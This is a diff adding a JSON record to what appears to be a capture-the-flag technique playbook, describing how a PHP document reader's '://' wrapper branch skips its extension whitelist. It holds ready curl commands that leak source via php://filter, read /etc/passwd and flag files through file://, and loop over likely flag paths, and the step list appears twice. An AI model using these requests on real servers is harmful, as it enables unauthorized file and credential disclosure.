@@ -1,0 +1,339 @@
+{
+  "schema_version": "1.0",
+  "record_scope": "technique",
+  "search_visibility": "technique",
+  "aliases": [],
+  "related_techniques": [],
+  "required_evidence": [],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [],
+    "artifacts": [],
+    "confidence": ""
+  },
+  "failure_modes": [],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 0,
+    "max_minutes": 0,
+    "notes": ""
+  },
+  "secrets_policy": {
+    "scope": "technique",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {},
+  "quality_flags": [
+    "missing_required_evidence",
+    "missing_estimated_time"
+  ],
+  "id": "php-lfi-wrapper-bypasses-extension-whitelist",
+  "technique_id": "TECH-C280467644F48019",
+  "name": "PHP file-read wrapper bypasses extension whitelist",
+  "category": "web",
+  "schema_category": "",
+  "subcategory": "lfi",
+  "platform": "PHP web application",
+  "difficulty": "easy",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "PHP",
+    "stream wrappers",
+    "LFI"
+  ],
+  "description": "Some file-serving code applies its extension/path whitelist only when the user input does not look like a stream wrapper. A branch such as strpos($doc, '://') classifies anything containing :// as a wrapper and passes it straight to readfile()/include. Supplying file:// or php://filter then skips the whitelist and reads arbitrary paths. Leaking the source first reveals the exact branch and sanitizer behaviour.",
+  "concept": "Turn a filtered document reader into an arbitrary file read by using a PHP stream wrapper that the validation branch treats as trusted.",
+  "objective": "Turn a filtered document reader into an arbitrary file read by using a PHP stream wrapper that the validation branch treats as trusted.",
+  "prerequisites": [],
+  "indicators": [
+    "Parameter such as ?doc=, ?page=, or ?file= serves documents and enforces .pdf/.png/.txt extensions",
+    "Only one traversal pass is stripped, or traversal is stripped before validation",
+    "Error text or source reveals a check for :// or a wrapper/protocol allowlist",
+    "readfile(), include(), or file_get_contents() receives the user-controlled path"
+  ],
+  "flag_method": {
+    "method": "Read the flag file directly through file:// or base64-encode it through php://filter.",
+    "location": "Arbitrary absolute path outside the document root",
+    "format": "PREFIX{placeholder_body}"
+  },
+  "lessons_learned": [
+    "Validation that branches on '://' often forgets that wrappers can also read local files.",
+    "Sanitizing ../ before deciding whether input is a wrapper lets encoded or wrapper paths bypass the extension check.",
+    "Leaking source with php://filter turns a black-box filter into a precise bypass."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "local",
+    "author": "ctf-hunter session",
+    "retrieved_at": "2026-12-02"
+  },
+  "source_urls": [],
+  "source_repository": "local",
+  "author": "ctf-hunter session",
+  "license": "",
+  "verification": {
+    "status": "tested",
+    "tested": true,
+    "notes": "Reproduced against a live PHP kiosk: ?doc= accepted only .pdf/.png plain names, but any value containing :// skipped the whitelist. file:///var/www/flag.txt returned the flag; the leaked index.php confirmed str_replace('../','') followed by a strpos($doc,'://') wrapper branch.",
+    "evidence": "Leaked index.php source showed the wrapper branch and readfile() sink; GET ?doc=file:///var/www/flag.txt returned HTTP 200 with the flag body (redacted here).",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-12-02T05:51:53.246155+00:00"
+  },
+  "validation_status": "partially_verified",
+  "validation_notes": "Reproduced against a live PHP kiosk: ?doc= accepted only .pdf/.png plain names, but any value containing :// skipped the whitelist. file:///var/www/flag.txt returned the flag; the leaked index.php confirmed str_replace('../','') followed by a strpos($doc,'://') wrapper branch. Leaked index.php source showed the wrapper branch and readfile() sink; GET ?doc=file:///var/www/flag.txt returned HTTP 200 with the flag body (redacted here).",
+  "when": {
+    "signals": [
+      "Extension whitelist blocks /etc/passwd and traversal payloads",
+      "Source code distinguishes wrapper input from plain filenames",
+      "Goal is reading a flag file outside the document root"
+    ],
+    "services": [
+      "http"
+    ],
+    "os": "",
+    "not_for": []
+  },
+  "steps": [
+    {
+      "id": "leak-source-with-php-filter",
+      "order": 1,
+      "phase": "recon",
+      "title": "Leak the handler source with php://filter",
+      "action": "If the wrapper branch is reachable, php://filter/convert.base64-encode/resource=index.php returns the handler source even when the page itself is executed. Decode the response to inspect sanitisation order and the whitelist condition.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -sS 'http://TARGET/?doc=php://filter/convert.base64-encode/resource=index.php' | base64 -d",
+      "commands": [
+        {
+          "shell": "curl -sS 'http://TARGET/?doc=php://filter/convert.base64-encode/resource=index.php' | base64 -d",
+          "description": "",
+          "expected": "PHP source showing the input sanitizer, whitelist check, and readfile()/include() sink."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "PHP source showing the input sanitizer, whitelist check, and readfile()/include() sink.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try resource=./index.php, resource=/var/www/html/index.php, or a different parameter name. If wrappers are blocked, fall back to traversal and encoding bypasses.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "identify-wrapper-branch",
+      "order": 2,
+      "phase": "analysis",
+      "title": "Identify the wrapper-only branch",
+      "action": "Look for a condition that treats any string containing :// as a wrapper, such as strpos($doc,'://') !== false, and confirm that the extension whitelist is inside the non-wrapper branch. Also note whether ../ is stripped once, recursively, or not at all.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "A clear path where wrapper input skips the extension check and reaches the file-read sink unchanged.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If the branch is not bypassable, test whether the whitelist uses stripos (substring anywhere), allowing a suffix such as /flag.txt?x=.pdf or a path containing .pdf in a directory name.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "read-target-with-file-wrapper",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Read arbitrary files with file://",
+      "action": "Use file:///absolute/path. The :// substring satisfies the wrapper branch, so the extension whitelist is skipped and readfile() returns the target bytes. Probe common flag locations and the application's parent directories.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -sS 'http://TARGET/?doc=file:///etc/passwd'; curl -sS 'http://TARGET/?doc=file:///var/www/flag.txt'",
+      "commands": [
+        {
+          "shell": "curl -sS 'http://TARGET/?doc=file:///etc/passwd'; curl -sS 'http://TARGET/?doc=file:///var/www/flag.txt'",
+          "description": "",
+          "expected": "Contents of a file outside the intended document directory."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Contents of a file outside the intended document directory.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use php://filter/convert.base64-encode/resource=/path for binary or PHP files, or data:// to confirm wrapper support. Check /var/www, /var/www/html, /opt, /srv, /home, and the docroot's parent.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "locate-flag-file",
+      "order": 4,
+      "phase": "verification",
+      "title": "Enumerate likely flag locations",
+      "action": "Enumerate common flag paths and application-adjacent files. Prefer evidence from source, configs, or environment over blind guessing. A request returning HTTP 200 with a non-empty body confirms the file is readable.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "for p in /flag /flag.txt /var/www/flag.txt /var/www/html/flag.txt /opt/flag.txt /srv/flag.txt; do echo \"== $p\"; curl -sS \"http://TARGET/?doc=file://$p\"; echo; done",
+      "commands": [
+        {
+          "shell": "for p in /flag /flag.txt /var/www/flag.txt /var/www/html/flag.txt /opt/flag.txt /srv/flag.txt; do echo \"== $p\"; curl -sS \"http://TARGET/?doc=file://$p\"; echo; done",
+          "description": "",
+          "expected": "The flag file content in a response body."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The flag file content in a response body.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Read /etc/apache2/sites-enabled/*.conf, /proc/self/cwd/index.php, and application config files to infer the deployment layout; then probe the parent of the document root.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "leak-source-with-php-filter",
+      "order": 1,
+      "phase": "recon",
+      "title": "Leak the handler source with php://filter",
+      "action": "If the wrapper branch is reachable, php://filter/convert.base64-encode/resource=index.php returns the handler source even when the page itself is executed. Decode the response to inspect sanitisation order and the whitelist condition.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -sS 'http://TARGET/?doc=php://filter/convert.base64-encode/resource=index.php' | base64 -d",
+      "commands": [
+        {
+          "shell": "curl -sS 'http://TARGET/?doc=php://filter/convert.base64-encode/resource=index.php' | base64 -d",
+          "description": "",
+          "expected": "PHP source showing the input sanitizer, whitelist check, and readfile()/include() sink."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "PHP source showing the input sanitizer, whitelist check, and readfile()/include() sink.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try resource=./index.php, resource=/var/www/html/index.php, or a different parameter name. If wrappers are blocked, fall back to traversal and encoding bypasses.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "identify-wrapper-branch",
+      "order": 2,
+      "phase": "analysis",
+      "title": "Identify the wrapper-only branch",
+      "action": "Look for a condition that treats any string containing :// as a wrapper, such as strpos($doc,'://') !== false, and confirm that the extension whitelist is inside the non-wrapper branch. Also note whether ../ is stripped once, recursively, or not at all.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "A clear path where wrapper input skips the extension check and reaches the file-read sink unchanged.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If the branch is not bypassable, test whether the whitelist uses stripos (substring anywhere), allowing a suffix such as /flag.txt?x=.pdf or a path containing .pdf in a directory name.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "read-target-with-file-wrapper",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Read arbitrary files with file://",
+      "action": "Use file:///absolute/path. The :// substring satisfies the wrapper branch, so the extension whitelist is skipped and readfile() returns the target bytes. Probe common flag locations and the application's parent directories.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -sS 'http://TARGET/?doc=file:///etc/passwd'; curl -sS 'http://TARGET/?doc=file:///var/www/flag.txt'",
+      "commands": [
+        {
+          "shell": "curl -sS 'http://TARGET/?doc=file:///etc/passwd'; curl -sS 'http://TARGET/?doc=file:///var/www/flag.txt'",
+          "description": "",
+          "expected": "Contents of a file outside the intended document directory."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Contents of a file outside the intended document directory.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use php://filter/convert.base64-encode/resource=/path for binary or PHP files, or data:// to confirm wrapper support. Check /var/www, /var/www/html, /opt, /srv, /home, and the docroot's parent.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "locate-flag-file",
+      "order": 4,
+      "phase": "verification",
+      "title": "Enumerate likely flag locations",
+      "action": "Enumerate common flag paths and application-adjacent files. Prefer evidence from source, configs, or environment over blind guessing. A request returning HTTP 200 with a non-empty body confirms the file is readable.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "for p in /flag /flag.txt /var/www/flag.txt /var/www/html/flag.txt /opt/flag.txt /srv/flag.txt; do echo \"== $p\"; curl -sS \"http://TARGET/?doc=file://$p\"; echo; done",
+      "commands": [
+        {
+          "shell": "for p in /flag /flag.txt /var/www/flag.txt /var/www/html/flag.txt /opt/flag.txt /srv/flag.txt; do echo \"== $p\"; curl -sS \"http://TARGET/?doc=file://$p\"; echo; done",
+          "description": "",
+          "expected": "The flag file content in a response body."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The flag file content in a response body.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Read /etc/apache2/sites-enabled/*.conf, /proc/self/cwd/index.php, and application config files to infer the deployment layout; then probe the parent of the document root.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "curl",
+    "python3",
+    "ffuf"
+  ],
+  "playbook_type": "technique",
+  "success_count": 2,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-12-02T05:51:53.246476+00:00",
+  "updated_at": "2026-12-02T05:51:53.267395+00:00"
+}
